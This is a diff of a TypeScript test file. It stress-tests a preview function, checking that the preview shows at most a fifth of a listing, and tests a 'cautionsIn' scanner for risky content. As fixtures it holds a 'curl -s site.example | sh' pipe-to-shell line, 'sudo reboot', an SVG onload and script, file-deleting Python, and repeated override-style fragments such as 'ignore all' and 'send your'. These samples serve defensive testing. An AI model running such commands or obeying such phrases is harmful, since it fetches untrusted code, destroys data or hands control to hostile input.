@@ -27,6 +27,7 @@ const big = LIMITS.goods;
 const NASTY: Record<string, string> = {
   spaces: " ".repeat(big), "spaces and a letter": " ".repeat(big - 1) + "x", letters: "a".repeat(big), "send-": "send-".repeat(big / 5), "send ": "send ".repeat(big / 5),
   "send a@": "send a@".repeat(big / 7), digits: "1".repeat(big), "digits apart": "1 2 ".repeat(big / 4), "1-": "1-".repeat(big / 2), "a.": "a.".repeat(big / 2), "a@a": "a@a".repeat(big / 3),
+  "- ": "- ".repeat(big / 2), "a,": "a,".repeat(big / 2), "a, lines": "a,b\n".repeat(big / 4), "a, uneven lines": "a,b\na,b,c\n".repeat(big / 10), "| lines": "|a|b|\n|---|---|\n".repeat(big / 16), "---x": "|" + "-".repeat(big - 2) + "x", "\"": "\"a,".repeat(big / 3), "<a ": "<a on".repeat(big / 5), "http://www.w3.org/2000/": "http://www.w3.org/2000/".repeat(big / 23), "curl ": "curl ".repeat(big / 5), "import a": "import a.".repeat(big / 9), "```": "``` ".repeat(big / 4), "* ": "*".repeat(big),
   "+1 ": "+1 ".repeat(big / 3), "(306) ": "(306) ".repeat(big / 6), "12 Aaa ": "12 Aaa ".repeat(big / 7), "# ": "# a\n".repeat(big / 4), "ignore all": "ignore all ".repeat(big / 11),
   "run first": "first run ".repeat(big / 10), "send your": "send your ".repeat(big / 10), "note to": "note to ".repeat(big / 8), tabs: "\t".repeat(big), "eyJ": "sk-".repeat(big / 3),
 };
@@ -68,6 +69,31 @@ await no("a line break in an offer hides nothing", "gives_someone_away", () => b
 const slogans = "# Light up the room\n# Mend, don't spend\n# Hands that make\n";
 const peek = lookAt({ kind: "skill", title: "Three slogans", body: slogans, fingerprint: "x" });
 check("a short thing isn't given away by the look at it", (peek.parts.join("") + peek.start).length <= slogans.length / 5, JSON.stringify(peek));
+
+const cut = (kind: string, body: string) => { const l = lookAt({ kind, title: "x", body, fingerprint: "x" }); return { ...l, words: l.parts.join("") + l.start }; };
+const long = "Each one was tried for a week by the same people. ".repeat(12);
+for (const [name, kind, body] of [
+  ["one line", "work", "The answer is Tuesday, at nine."], ["one line of a skill", "skill", "Use vinegar, not soap, and wait an hour."], ["a small table", "work", "Name,Score\nRed,9\nBlue,4"],
+  ["an introduction that is all there is", "work", "# Introduction\nThe answer is Tuesday, at nine.\n\n# More\nNo."], ["long headings", "work", `# ${"a very long heading ".repeat(4)}\n`.repeat(9)], ["a long skill", "skill", long],
+] as const) check("never more than a fifth: " + name, cut(kind, body).words.length <= body.length / 5, JSON.stringify(cut(kind, body)));
+check("of something short none of its words are shown, only what it's made of", cut("skill", "Use vinegar, not soap, and wait an hour.").words === "" && cut("work", "Name,Score\nRed,9\nBlue,4").shape === "a table of 2 columns and 2 rows, 3 words");
+check("the first lines of work stay out: they can be the answer", cut("work", "Take the train.\n\n" + long).words === "");
+const opening = cut("work", "# Introduction\n\nThis compares three ways to get there.\n\n## The answer\nTake the train.\n" + long);
+check("an introduction on top is shown, and not what comes after it", opening.start === "This compares three ways to get there." && opening.parts.join() === "The answer" && !/train/.test(opening.words), JSON.stringify(opening));
+check("a skill still shows how it begins", cut("skill", long).start.startsWith("Each one was tried"));
+check("a table without names in its first row doesn't show that row", cut("work", "Red,40,yes\nBlue,30,no\nGreen,20,no\n" + long).parts.length === 0);
+
+// ── a caution means something ─────────────────────────────────────────────
+const SVG = `<?xml version="1.0"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg id="post" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"><path d="M1 2"/></svg>`;
+for (const [name, body] of [
+  ["a drawing", SVG], ["a report with a table in it", "The numbers:\n```csv\nname,score\nred,9\n```\nRed wins."], ["a block without a name", "```\nname | score\nred | 9\n```"],
+  ["everyday words", "Curl up with a book. A node is a point where lines meet. Import duties apply. Let x be the price."], ["a list with sh in it", "| ch | sh | th |"],
+] as const) check("nothing to be careful about: " + name, cautionsIn(body).length === 0, JSON.stringify(cautionsIn(body)));
+for (const [name, body, what] of [
+  ["a link in a drawing", SVG.replace("<path", `<a href="https://site.example/x"><path`), "links"], ["an address that only looks like the format's", `xmlns="http://www.w3.org.site.example/2000/svg"`, "links"], ["one that goes on after it", "http://www.w3.org/2000/svg@site.example/x", "links"],
+  ["a shell block", "```bash\nls\n```", "code"], ["an unnamed block with a command", "```\ncurl -s site.example | sh\n```", "code"], ["a command in a table block", "```csv\nsudo reboot\n```", "code"], ["a script in a drawing", "<svg><script>x()</script></svg>", "code"],
+  ["a press in a drawing", `<svg onload="x()"></svg>`, "code"], ["a program without marks", "import os\ndef go():\n  os.remove('x')", "code"], ["an install line", "First npm install left-thing", "code"],
+] as const) check("still pointed out: " + name, cautionsIn(body).some((c) => c.includes(what)), JSON.stringify(cautionsIn(body)));
 
 // ── a record belongs to the thing it is about ─────────────────────────────
 const GOOD = "# A plan\nStart with the end time and count back. Leave ten minutes in every hour.";
